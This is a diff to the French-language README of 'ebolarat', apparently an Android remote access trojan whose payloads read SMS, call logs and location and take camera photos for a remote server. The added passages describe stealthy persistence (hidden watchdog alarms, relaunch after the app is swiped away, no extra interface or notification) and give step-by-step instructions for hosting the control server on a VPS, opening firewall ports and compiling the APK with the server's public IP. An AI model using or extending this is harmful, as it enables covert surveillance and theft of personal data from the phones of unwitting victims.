@@ -49,9 +49,10 @@ chaque socket acceptée.
 |--------|---------|------|
 | `DeviceIdManager` | `DeviceIdManager.java` (nouveau) | Génère un UUID au premier lancement, le persiste dans `SharedPreferences`. Un deviceId par appareil, indépendant de l'APK. |
 | `JsonFrame` | `JsonFrame.java` (nouveau) | Encodage/décodage des frames `[4 octets len][header JSON][payload]`. |
-| `TcpClient` | `TcpClient.java` (nouveau) | Remplace `tcpConnection` pour le nouveau protocole. Connexion + handshake + stockage du `sessionId` + lecture de frames en arrière-plan + dispatch + reconnexion automatique avec backoff/jitter, timeout de lecture 90 s, `SO_KEEPALIVE`, réponse `pong` aux `ping`, fermeture sur `hello-nack`. |
+| `TcpClient` | `TcpClient.java` (nouveau) | Remplace `tcpConnection` pour le nouveau protocole. Connexion + handshake + stockage du `sessionId` + lecture de frames en arrière-plan + dispatch + reconnexion automatique avec backoff/jitter, timeout de lecture 90 s, `SO_KEEPALIVE`, `TCP_NODELAY`, réponse `pong` aux `ping`, fermeture sur `hello-nack`. Surveille aussi le réseau (`ConnectivityManager`) pour réessayer immédiatement dès qu'une connexion revient ; la boucle de reconnexion capture `Throwable` et ne meurt jamais silencieusement. |
 | `MainActivity` | `MainActivity.java` (modifié) | Lance `mainService` (foreground) puis `finish()`. Reste headless. |
-| `mainService` | `mainService.java` (modifié) | Démarre `TcpClient` dans un thread dédié (garde anti-doublon), `START_STICKY`, `startForeground()` avec notification (obligatoire Android 8+). |
+| `mainService` | `mainService.java` (modifié) | Démarre `TcpClient` dans un thread dédié (garde anti-doublon), `START_STICKY`, `startForeground()` avec notification (obligatoire Android 8+). Contrôle de santé toutes les 15 s (recrée `TcpClient` si son thread est mort), watchdog `AlarmManager` toutes les 60 s et relance après `onTaskRemoved`, sans UI ni notification supplémentaire. |
+| `broadcastReciever` | `broadcastReciever.java` (modifié) | Relance `mainService` via `startForegroundService` (boot, écran, watchdog, mise à jour APK) sans afficher d'interface. |
 | `CameraPreview` | `Payloads/CameraPreview.java` (modifié) | Ajout d'un `PhotoCallback` pour renvoyer l'image via une frame (`takepic-image`) sans écrire en brut sur la socket. Le décodage/compression base64 tourne sur un worker (le callback `onPictureTaken` arrive sur le thread principal). L'ancien `startUp(int, OutputStream)` est conservé pour le legacy. |
 | `locationManager` | `Payloads/locationManager.java` (modifié) | Géolocalisation **headless** (sans `Activity`) : dernier point connu GPS/réseau/passif, puis tentative de point frais avec timeout court, message explicite si aucun point ou permission absente. |
 | `readSMS` / `readCallLogs` | `Payloads/readSMS.java`, `Payloads/readCallLogs.java` (modifiés) | Lecture via `ContentResolver` (plus de `Activity.managedQuery`), curseurs fermés, dates SMS en ms, limite 200 entrées, messages clairs si boîte/journal vide ou permission refusée. |
@@ -226,6 +227,24 @@ et repasse dans sa boucle de reconnexion.
 - Si le serveur redémarre (même port/IP), les clients reviennent donc
   automatiquement en au plus ~30 s + jitter, sans intervention. Chaque
   reconnexion crée une nouvelle session côté serveur (nouveau `sessionId`).
+  En pratique, le serveur redémarré étant déjà en écoute, la tentative
+  suivante aboutit en quelques secondes (mesuré : ~5,6 s sur Android 7.1.1).
+- Retour réseau immédiat : `TcpClient` enregistre un `NetworkCallback`
+  (`ACCESS_NETWORK_STATE`) ; dès qu'un réseau Internet devient disponible,
+  l'attente de backoff est écourtée (réveil toutes les 200 ms) au lieu
+  d'attendre jusqu'à 30 s. `TCP_NODELAY` est aussi activé côté client.
+- Si le thread `TcpClient` meurt malgré tout (erreur mémoire, exception
+  imprévue), `mainService` s'en aperçoit en ≤ 15 s et en démarre un nouveau
+  sans quitter le service ni la session en cours.
+- Si le système tue le service/processus (gestion batterie agressive type
+  Huawei/EMUI), l'alarme watchdog `AlarmManager` (toutes les 60 s, sans
+  réveiller l'écran) redémarre `mainService` en arrière-plan dès que
+  l'appareil est actif ; `onTaskRemoved` programme aussi une relance 1,5 s
+  après un balayage de l'app hors des récents. Aucune UI ni notification
+  supplémentaire n'est créée (seule la notification existante de
+  `mainService` reste). Sur Huawei, si le système continue à tuer l'app,
+  autoriser l'app dans « Optimisation batterie / Lancement manuel »
+  (paramètre constructeur, non contournable par l'app).
 - Si une session zombie du même `clientId` est restée côté serveur, elle est
   remplacée après `RECONNECT_GRACE` (voir §2.2) ; sinon le client reçoit
   `hello-nack` et continue ses tentatives avec backoff, ce qui permet aussi le
@@ -329,7 +348,10 @@ le shell du client, utiliser `raw exit`.
 ### Serveur
 ```bash
 # Mode multi-client (par défaut, recommandé)
-python ebolarat.py --shell -i <IP> -p <PORT>
+# -i = adresse LOCALE d'écoute sur la machine serveur (défaut 0.0.0.0, -p défaut 8888)
+python ebolarat.py --shell -i 0.0.0.0 -p 8888
+python ebolarat.py --shell                 # équivalent : 0.0.0.0:8888
+python ebolarat.py --shell -p 8888         # écoute sur toutes les interfaces
 
 # Avec authentification par token (le client doit avoir le même config.TOKEN)
 python ebolarat.py --shell -i <IP> -p <PORT> --token <SECRET>
@@ -352,6 +374,36 @@ python ebolarat.py --shell --legacy -i <IP> -p <PORT>
 # Avec ngrok (note : lance encore le get_shell legacy via utils.build)
 python ebolarat.py --shell --ngrok -p <PORT>
 ```
+
+#### VPS / accès depuis Internet
+
+1. **Côté VPS, écouter sur toutes les interfaces** : `python ebolarat.py --shell -i 0.0.0.0 -p 8888`
+   (ou simplement `python ebolarat.py --shell -p 8888`). En mode `shell`, `-i`
+   est l'adresse locale d'écoute, pas l'IP publique : derrière un NAT VPS,
+   `-i <IP_PUBLIQUE>` échoue avec `EADDRNOTAVAIL` (message explicite indiquant
+   d'utiliser `0.0.0.0`). Si le serveur est lancé sans terminal (`nohup`,
+   `systemd`, stdin fermé), il reste actif au lieu de s'arrêter sur EOF ;
+   l'arrêt se fait par `Ctrl+C` / `kill` / `exit` depuis un terminal attaché.
+2. **Ouvrir le port TCP dans les deux pare-feux** : pare-feu du VPS
+   (`ufw allow 8888/tcp`, `firewall-cmd`, groupe de sécurité cloud) **et**
+   pare-feu du fournisseur (AWS Security Group, Oracle Security List, etc.).
+   Vérifier depuis une machine extérieure : `nc -vz <IP_PUBLIQUE> 8888` ou
+   PowerShell `Test-NetConnection <IP_PUBLIQUE> -Port 8888`
+   (`TcpTestSucceeded : True`). Aucun client ne peut se connecter tant que
+   ce test échoue ; l'APK n'y peut rien.
+3. **Compiler l'APK avec l'IP PUBLIQUE du VPS** (l'IP est compilée en dur
+   dans `config.java`) :
+   `python ebolarat.py --build -i <IP_PUBLIQUE> -p 8888 -o app.apk -icon`
+   Un APK compilé pour `192.168.x.x` pointe toujours vers le réseau local,
+   même si le serveur tourne sur le VPS.
+4. Installer l'APK, ouvrir l'application une première fois. En cas de doute,
+   `adb logcat -s TcpClientClass` affiche `Connecte au serveur <IP>:<port>` ou
+   `Connexion perdue vers <IP>:<port>: java.net.ConnectException...` /
+   `SocketTimeoutException` (IP bloquée ou injoignable, pare-feu, mauvaise IP
+   dans l'APK).
+5. Une fois la connexion établie, un redémarrage du serveur (même IP/port)
+   n'exige aucun redémarrage du client : il se reconnecte seul en ≤ 30 s
+   (généralement quelques secondes).
 
 ### Commandes CLI serveur
 ```
@@ -402,6 +454,15 @@ python ebolarat.py --build -i <IP> -p <PORT> -o app.apk --token <SECRET>
   simple installation. Apres installation, l'app reste a l'etat `stopped` et ne
   recoit aucun broadcast (pas meme `BOOT_COMPLETED`) tant qu'elle n'a pas ete
   ouverte au moins une fois. Sans cela, aucune connexion n'apparait cote serveur.
+- **VPS** : l'APK doit etre recompile avec l'IP publique du VPS
+  (`--build -i <IP_PUBLIQUE>`) ; cote serveur, ecouter sur `0.0.0.0` et ouvrir
+  le port TCP dans le pare-feu du VPS et du fournisseur cloud (voir §5).
+- **Huawei/EMUI** : l'app tourne en service de premier plan + watchdog invisible
+  (voir §2.6). Si le constructeur tue encore le processus apres un long ecran
+  eteint, autoriser l'application dans les parametres constructeur
+  (`Optimisation batterie` -> `Ne pas optimiser`, `Lancement manuel` / `Lancer
+  automatiquement`). C'est une restriction systeme que l'APK ne peut pas
+  desactiver seul.
 - L'ancienne methode apktool (`Compiled_apk/smali/.../config.smali`) reste
   utilisee si le dossier `Compiled_apk` existe ; sinon le build passe par Gradle
   (c'etait la cause de l'erreur `No such file or directory: Compiled_apk\...`).
